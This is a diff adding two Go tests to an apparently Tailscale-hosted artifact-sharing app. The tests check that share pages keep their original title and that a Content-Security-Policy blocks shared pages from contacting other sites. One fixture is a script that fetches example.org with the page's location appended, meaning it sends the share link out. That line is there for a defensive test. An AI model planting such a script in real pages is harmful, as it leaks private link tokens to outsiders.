@@ -77,3 +77,40 @@ func TestShareLinkGonePage(t *testing.T) {
 		}
 	}
 }
+
+// A link's page has the title the artifact had when the link was made: one edited later stays in the tailnet.
+// A link from before titles were kept has the entry's name.
+func TestShareLinkKeepsItsTitle(t *testing.T) {
+	a, app, sh := newShareApp(t)
+	body, ct := multipartBody(t, map[string]string{"title": "旅行"}, map[string]string{"image.png": "x", "image-2.png": "x"})
+	var out struct{ Artifact Meta }
+	json.Unmarshal(post(app, body, ct).Body.Bytes(), &out)
+	id := out.Artifact.ID
+	tok := makeShare(t, app, id, `{"days":1}`).Token
+	if rec := do(app, "PATCH", "/api/artifacts/"+id, `{"title":"社外秘"}`, page...); rec.Code != 200 {
+		t.Fatalf("edit: %d %s", rec.Code, rec.Body)
+	}
+	if p := do(sh, "GET", "/s/"+tok+"/", "").Body.String(); !strings.Contains(p, "<h1>旅行</h1>") || strings.Contains(p, "社外秘") {
+		t.Errorf("the link's page:\n%s", p)
+	}
+	old, err := a.shares.Add(Share{ID: id, Version: 1, Created: time.Now()})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if p := do(sh, "GET", "/s/"+old.Token+"/", "").Body.String(); !strings.Contains(p, "<h1>image.png</h1>") || strings.Contains(p, "社外秘") {
+		t.Errorf("an older link's page:\n%s", p)
+	}
+}
+
+// A shared page's script may read its own files, and sends nothing to other sites (its link, say).
+func TestSharedPageConnectsOnlyHome(t *testing.T) {
+	a, app, sh := newShareApp(t)
+	m := publish(t, app, "", map[string]string{"index.html": "<script>fetch('https://example.org/?'+location)</script>"})
+	tok := makeShare(t, app, m.ID, `{"days":1}`).Token
+	if csp := do(sh, "GET", "/s/"+tok+"/index.html", "").Header().Get("Content-Security-Policy"); !strings.HasSuffix(csp, "; connect-src "+shareBase) {
+		t.Errorf("shared: %q", csp)
+	}
+	if csp := do(a.FilesHandler(), "GET", "/"+m.ID+"/v1/index.html", "").Header().Get("Content-Security-Policy"); !strings.HasPrefix(csp, "sandbox allow-scripts") || strings.Contains(csp, "connect-src") {
+		t.Errorf("in the tailnet: %q", csp) // its pages may fetch what they like
+	}
+}
